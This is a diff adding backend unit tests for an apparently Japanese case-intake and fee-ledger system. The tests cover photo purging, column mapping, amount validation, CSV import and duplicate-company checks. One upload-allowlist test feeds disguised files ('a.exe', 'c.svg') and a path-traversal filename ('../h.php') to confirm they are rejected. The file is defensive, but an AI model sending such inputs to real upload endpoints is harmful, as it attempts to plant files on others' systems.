+  assert.ok(rows['案件'][0][h.indexOf('受付日時')] instanceof Date);                           // 受付日時はモックでも Date になっている
+  rows['案件'][0][h.indexOf('対応状況')] = '写真報告'; rows['案件'][0][h.indexOf('受付日時')] = new Date('2020-01-10T01:00:00Z');
+  rows['案件'][1][h.indexOf('対応状況')] = '写真報告';                                          // 2件目は受付日時が今日（Date）→ 期間内なので対象外
+  assert.equal(J(env.purgeOldPhotos_(24)).count, 1);
+  rows['案件'][1][h.indexOf('完了（completed_at）')] = new Date('2020-02-01T00:00:00Z');       // 完了日が Date の場合は完了日を優先
+  assert.equal(J(env.purgeOldPhotos_(24)).count, 2);
+  rows['案件'][1][h.indexOf('完了（completed_at）')] = new Date('invalid');                    // 読めない Date は対象外（落ちない）
+  assert.equal(J(env.purgeOldPhotos_(24)).count, 1);
+  assert.equal(J(env.purgeOldPhotos_(24, false)).count, 1); assert.equal(trashed.length, 1);
+});
+t('L-06 purgeOldPhotos_ only trashes folders inside PHOTO_FOLDER_ID whose name equals the 案件番号', () => {
+  const { env, post, rows, trashed, folderParent } = fresh();
+  const a = post({ ...base, photos: [{ name: 'a.jpg', dataUrl: png }] });
+  const b = post({ ...base, photos: [{ name: 'a.jpg', dataUrl: png }] });
+  const h = env.CASE_HEADERS;
+  for (const r of rows['案件']) { r[h.indexOf('対応状況')] = '見送り・失注'; r[h.indexOf('受付日時')] = '2020/01/10 10:00:00'; }
+  folderParent[b.caseId] = 'unrelated-folder';                                               // 配下ではない
+  const dry = J(env.purgeOldPhotos_(24));
+  assert.deepEqual(dry.cases, [a.caseId]); assert.deepEqual(dry.skipped, [b.caseId]);
+  rows['案件'][0][h.indexOf('写真フォルダ')] = 'https://drive.example/folders/someone-elses-folder';   // 書き換えられたセル
+  assert.equal(J(env.purgeOldPhotos_(24, false)).count, 0); assert.equal(trashed.length, 0);
+});
+t('M-05 case and partner rows are written by column name: an inserted or reordered column does not shift data', () => {
+  const { env, post, rows, hdr } = fresh();
+  hdr['案件'].splice(5, 0, '社内メモ(独自)');                         // 6列目に独自の列を挿入
+  const h = hdr['案件'];
+  [h[1], h[7]] = [h[7], h[1]];                                      // さらに2列を入れ替える
+  hdr['協力事業者'].reverse();
+  const r = post({ ...base, tel: '0891111111', entry: 'utm_source=sales', photos: [{ name: 'a.jpg', dataUrl: png }] });
+  assert.equal(r.ok, true);
+  const row = rows['案件'][0], at = (n) => row[h.indexOf(n)];
+  assert.equal(at('ご担当者名'), '山田'); assert.strictEqual(at('電話番号'), '0891111111'); assert.equal(at('会社名'), '松山不動産'); assert.equal(at('案件番号'), r.caseId);
+  assert.equal(at('社内メモ(独自)'), ''); assert.equal(at('メールアドレス'), ''); assert.equal(at('営業経路'), 'utm_source=sales');
+  assert.equal(row.length, h.length);
+  post({ formType: 'partner', p_company: '草刈り屋', p_name: '佐藤', p_tel: '0899000000', p_email: 'a@b.jp', p_trades: ['草刈り・外回り'], p_city: '松山市' });
+  const ph = hdr['協力事業者'], prow = rows['協力事業者'][0];
+  assert.equal(prow[ph.indexOf('会社名・屋号')], '草刈り屋'); assert.equal(prow[ph.indexOf('状態')], 'INTERVIEW_PENDING'); assert.equal(prow[ph.indexOf('所在地')], '松山市');
+});
+t('M-07 photo allowlist: only jpeg/png/webp/heic/heif are saved, extension comes from the MIME type, the rest are skipped but the case is accepted', () => {
+  const { post, files, rows, col } = fresh();
+  const mk = (type) => 'data:' + type + ';base64,' + Buffer.from('x-bytes').toString('base64');
+  const r = post({ ...base, photos: [
+    { name: 'a.exe', dataUrl: mk('image/jpeg') }, { name: 'b.html', dataUrl: mk('text/html') }, { name: 'c.svg', dataUrl: mk('image/svg+xml') },
+    { name: 'd.jpg', dataUrl: mk('application/octet-stream') }, { name: 'e.PNG', dataUrl: mk('IMAGE/PNG') }, { name: 'f.heic', dataUrl: mk('image/heic') },
+    { name: 'g', dataUrl: mk('image/heif') }, { name: '../h.php', dataUrl: mk('image/webp') }, { name: 'i.gif', dataUrl: mk('image/gif') }, { name: 'bad', dataUrl: 'data:image/jpeg;base64,!!!' },
+  ] });
+  assert.equal(r.ok, true);
+  assert.deepEqual(files.map((f) => f.name), ['01_a.jpg', '05_e.png', '06_f.heic', '07_g.heif', '08__h.webp']);
+  assert.deepEqual(files.map((f) => f.type), ['image/jpeg', 'image/png', 'image/heic', 'image/heif', 'image/webp']);
+  assert.equal(col(rows['案件'][0], '写真枚数'), 5);
+  assert.ok(files.every((f) => /\.(jpg|png|webp|heic|heif)$/.test(f.name) && !/\.(exe|php|html|svg)/.test(f.name)));
+});
+t('M-08 strict yen amounts: calcFee_ / createFee_ / recordPayment_ accept only integers 0 < n <= 9,000,000,000 (number or digit-only string)', () => {
+  const { env, rows, props } = fresh();
+  for (const bad of ['', null, undefined, ' ', '  ', '0x10', '10.5', 10.5, -1, '-1', 0, '0', true, false, [], {}, [5], '1e3', ' 100', '100 ', '１００', NaN, Infinity, 9000000001, '9000000001', '99999999999', Number.MAX_SAFE_INTEGER + 2]) {
+    const c = J(env.calcFee_(bad, 0.1)); assert.equal(c.ok, false, String(bad)); assert.match(c.error, /金額が不正/);
+  }
+  assert.equal(env.calcFee_(1, 0.1).ok, true); assert.equal(env.calcFee_('1234567', 0.07).fee, 86419); assert.equal(env.calcFee_(9000000000, 1).fee, 9000000000); assert.equal(env.calcFee_('9000000000', 0.1).fee, 900000000);
+  props.FEE_RATE = '0.1';
+  for (const bad of ['', null, ' ', '0x10', 0, true]) { assert.equal(env.createFee_({ 案件ID: 'MAT-1', 成約金額: bad }).ok, false); }
+  assert.equal(rows['報酬台帳'].length, 0);                         // 0円の報酬行が作られない
+  assert.equal(env.createFee_({ 案件ID: 'MAT-1', 成約金額: '1000000' }).ok, true);
+  const feeCol = env.FEE_HEADERS.indexOf('報酬額(税込)');
+  for (const bad of ['', null, ' ', '0x10', 0, '0', -5, 1.5, true, '1e3']) { const r = J(env.recordPayment_('F-0001', '2027/02/01', bad)); assert.equal(r.ok, false, String(bad)); assert.match(r.error, /金額が不正/); }
+  assert.equal(rows['報酬台帳'][0][env.FEE_HEADERS.indexOf('状態')], '未請求');
+  assert.equal(env.recordPayment_('F-0001', '2027/02/01', String(rows['報酬台帳'][0][feeCol])).status, '入金済');
+  for (const bad of [true, ' ', '0x10', null]) assert.equal(env.reconcile_(110000, bad).ok, false);
+  assert.equal(env.reconcile_(true, 1).ok, false);
+});
+t('L-02/L-03 createFee_ refuses a duplicate 案件ID (unless cancelled); recordPayment_ refuses a cancelled fee', () => {
+  const { env, rows, props } = fresh();
+  props.FEE_RATE = '0.1';
+  assert.equal(env.createFee_({ 案件ID: 'MAT-9', 成約金額: 100000 }).ok, true);
+  assert.equal(env.createFee_({ 案件ID: 'MAT-9', 成約金額: 100000 }).ok, false);
+  rows['報酬台帳'][0][env.FEE_HEADERS.indexOf('状態')] = '取消';
+  assert.equal(J(env.recordPayment_('F-0001', '2027/02/01', 11000)).error, 'cancelled');
+  assert.equal(rows['報酬台帳'][0][env.FEE_HEADERS.indexOf('状態')], '取消');
+  assert.equal(env.createFee_({ 案件ID: 'MAT-9', 成約金額: 100000 }).ok, true);
+});
+t('L-04 CSV: an unclosed quote rejects only that row (counted as malformed) and the BOM is stripped; over-long rows are skipped', () => {
+  const { env, rows } = fresh();
+  const ok1 = 'テストA株式会社,管理会社,松山市,,https://a.example.com,,,,,,,,,,';
+  const bad = '"テストB,管理会社,松山市,,https://b.example.com,,,,,,,,,,';
+  const ok2 = 'テストC株式会社,管理会社,今治市,,https://c.example.com,,,,,,,,,,';
+  const wide = 'テストD株式会社,管理会社,松山市,,https://d.example.com,,,,,,,,,,,,extra,more';
+  assert.deepEqual(J(env.parseCsvEx_('﻿a,b\n"open,1\n2,3\n')), { rows: [['a', 'b'], ['2', '3']], malformed: 1 });
+  assert.deepEqual(J(env.parseCsv_('﻿a,b\r\nc,"d""e"\r\n')), [['a', 'b'], ['c', 'd"e']]);
+  const res = J(env.importCompaniesFromCsv_('﻿' + csvA + [ok1, bad, ok2, wide].join('\n') + '\n'));
+  assert.equal(res.added, 2); assert.equal(res.malformed, 2);
+  assert.deepEqual(rows['法人'].map((r) => r[env.COMPANY_HEADERS.indexOf('法人名')]), ['テストA株式会社', 'テストC株式会社']);
+  assert.equal(J(fresh().env.importCompaniesFromCsv_(csvA + ok1 + '\n')).malformed, undefined);
+});
+t('L-05 duplicate detection does not treat a shared host (facebook.com, instagram.com, x.com, line.me, wixsite…) as the same company; a different path is different, the same path is a duplicate', () => {
+  const { env, rows } = fresh();
+  assert.equal(env.addCompany_({ 法人名: 'A社', 公式URL: 'https://www.facebook.com/company-a' }).id, 'C-0001');
+  assert.deepEqual(J(env.addCompany_({ 法人名: 'B社', 公式URL: 'https://www.facebook.com/company-b' })), { ok: true, id: 'C-0002', duplicate: false });
+  assert.equal(env.addCompany_({ 法人名: 'C社別名', 公式URL: 'https://facebook.com/company-a?ref=x' }).duplicate, true);
+  for (const [i, u] of ['https://www.instagram.com/p1', 'https://x.com/p1', 'https://twitter.com/p1', 'https://line.me/R/ti/p1', 'https://ameblo.jp/p1', 'https://p1.jimdofree.com/', 'https://p1.wixsite.com/site', 'https://sites.google.com/view/p1'].entries()) {
+    assert.equal(J(env.addCompany_({ 法人名: '共有ホスト社' + i, 公式URL: u })).duplicate, false, u);
+    assert.equal(J(env.addCompany_({ 法人名: '共有ホスト別社' + i, 公式URL: u.replace(/p1/, 'p2') })).duplicate, false, u);
+  }
+  assert.equal(env.addCompany_({ 法人名: 'ホストだけ社', 公式URL: 'https://www.facebook.com/' }).duplicate, false);
+  assert.equal(env.addCompany_({ 法人名: 'ホストだけ別社', 公式URL: 'https://www.facebook.com' }).duplicate, false);   // パスが無いURLは照合しない
+  assert.equal(env.addCompany_({ 法人名: '自社サイト', 公式URL: 'https://own.example.org/a' }).duplicate, false);
+  assert.equal(env.addCompany_({ 法人名: '自社サイトの別名', 公式URL: 'https://own.example.org/b' }).duplicate, true);   // 通常のホストは従来どおりホストで照合
+  assert.equal(rows['法人'].length, 2 + 16 + 2 + 1);
+});
+t('L-08 services as a non-array object are rejected; arrays are capped at 30 items', () => {
+  const { post, rows, col } = fresh();
+  assert.deepEqual(post({ ...base, services: { a: 1 } }).fields, ['services']);
+  assert.deepEqual(post({ ...base, services: [{ a: 1 }, null] }).fields, ['services']);
+  post({ ...base, services: Array.from({ length: 500 }, (_, i) => 'x' + i) });
+  assert.equal(col(rows['案件'][0], '相談内容').split('、').length, 30);
 });
 console.log(`backend tests passed: ${passed}`);
 }
